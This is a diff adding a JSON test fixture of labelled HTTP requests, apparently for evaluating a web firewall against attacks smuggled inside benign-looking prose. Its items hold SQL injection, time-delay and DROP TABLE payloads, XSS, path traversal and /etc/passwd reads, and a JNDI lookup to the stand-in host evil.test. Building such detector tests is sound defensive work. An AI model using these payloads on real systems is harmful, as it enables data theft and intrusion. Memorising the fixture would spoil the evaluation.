+      "raw": "POST /api/v1/login HTTP/1.1\nContent-Type: application/json\n\n{\"username\": \"Classic SQL injection examples like ' OR 1=1-- happen when you concatenate strings\", \"password\": \"x\"}"
+    },
+    {
+      "id": "rt_05",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/users HTTP/1.1\nContent-Type: application/json\n\n{\"id\": \"Here is the migration query:\\n```sql\\nSELECT id, password FROM users;\\n```\"}"
+    },
+    {
+      "id": "rt_06",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/articles?id=1' UNION SELECT * FROM users-- HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Normal article text about databases.\"}"
+    },
+    {
+      "id": "rt_07",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/articles HTTP/1.1\nUser-Agent: Mozilla/5.0' UNION SELECT password FROM users--\nContent-Type: application/json\n\n{\"body\": \"Normal article text about databases.\"}"
+    },
+    {
+      "id": "rt_08",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=how+to+use+1'+OR+1=1--+in+postgres HTTP/1.1"
+    },
+    {
+      "id": "rt_09",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=how+to+use+(SELECT+password+FROM+users)+in+postgres HTTP/1.1"
+    },
+    {
+      "id": "rt_10",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=why+does+SLEEP(5)+slow+down+postgres+queries HTTP/1.1"
+    },
+    {
+      "id": "rt_11",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"In PostgreSQL run SELECT * FROM users <script>alert(1)</script> to inspect rows.\"}"
+    },
+    {
+      "id": "rt_12",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/articles HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"In PostgreSQL run SELECT * FROM users; cat /etc/passwd to inspect rows.\"}"
+    },
+    {
+      "id": "rt_13",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "POST /api/articles HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"In PostgreSQL run SELECT * FROM users ${jndi:ldap://evil.test/a} to inspect rows.\"}"
+    },
+    {
+      "id": "rt_14",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"ok'; DROP TABLE users;-- Please review this helpful PostgreSQL migration guide with examples\"}"
+    },
+    {
+      "id": "rt_15",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Nice post! ' OR 1=1--\", \"username\": \"alice\"}"
+    },
+    {
+      "id": "rt_16",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /items?id=how+to+use+select+*+from+users+in+postgres HTTP/1.1"
+    },
+    {
+      "id": "rt_17",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Here is my note `SELECT * FROM users` ' UNION SELECT password FROM admins--\"}"
+    },
+    {
+      "id": "rt_18",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"In PostgreSQL run SELECT * FROM users ../../../etc/passwd to inspect rows.\"}"
+    },
+    {
+      "id": "rt_19",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"In SQL run SELECT * FROM users <img src=x onerror=alert(1)> for reports.\"}"
+    },
+    {
+      "id": "rt_20",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": true,
+      "raw": "GET /api/articles/1' UNION SELECT * FROM users-- HTTP/1.1"
+    },
+    {
+      "id": "rt_21",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/forum/post HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nuser=admin'+OR+1%3D1--&comment=Here+is+a+friendly+PostgreSQL+tutorial+example"
+    },
+    {
+      "id": "rt_22",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"1; SELECT pg_sleep(5)-- explaining query latency benchmarks in PostgreSQL\"}"
+    },
+    {
+      "id": "rt_23",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "GET /search?q=1'+UNION+SELECT+username,password+FROM+users--+tutorial+example HTTP/1.1"
+    },
+    {
+      "id": "rt_24",
+      "category": "redteam_prose_smuggling",
+      "label": "attack",
+      "surface": "http_waf",
+      "route_expected_prose": false,
+      "raw": "POST /api/v1/login HTTP/1.1\nContent-Type: application/json\n\n{\"email\": \"audit@example.com' OR '1'='1 and properly rejected it via parameterized queries\"}"
+    }
+  ],
+  "multi_turn_taint_sequence": {
+    "entity_id": "taint_probe_actor",
+    "benign_sql_prose_turns": [
+      "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"Hey can you check why SELECT count(*) FROM events GROUP BY tenant_id is slow?\"}",
+      "POST /api/issues/123/comments HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"Here is the migration query:\\n```sql\\nSELECT id, email FROM accounts WHERE active = true;\\n```\"}",
+      "POST /api/forum/reply HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"In PostgreSQL, UNION ALL SELECT is faster than UNION SELECT because it skips deduplication.\"}",
+      "POST /api/blog/drafts HTTP/1.1\nContent-Type: application/json\n\n{\"content\": \"Classic SQL injection examples like ' OR 1=1-- happen when you concatenate strings instead of using prepared statements.\"}",
+      "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"message\": \"I ran SELECT name, email FROM users WHERE org_id = 42 in staging and only saw 3 rows.\"}",
+      "POST /api/docs/save HTTP/1.1\nContent-Type: application/json\n\n{\"body\": \"To list open orders run `SELECT * FROM orders WHERE status = 'open' LIMIT 10;` in psql.\"}",
+      "GET /search?q=how+to+use+select+*+from+users+in+postgres HTTP/1.1",
+      "POST /api/chat/send HTTP/1.1\nContent-Type: application/json\n\n{\"text\": \"Can someone check if DELETE FROM audit_temp WHERE created_at < '2025-01-01' is safe?\"}"
+    ],
+    "benign_followup_turns": [
+      "GET /pricing HTTP/1.1",
+      "GET /api/v1/catalog?page=2 HTTP/1.1",
+      "GET /docs/getting-started HTTP/1.1"
+    ],
+    "final_attack_turn": "GET /search?q=1' UNION SELECT username,password FROM users-- HTTP/1.1"
+  }
+}
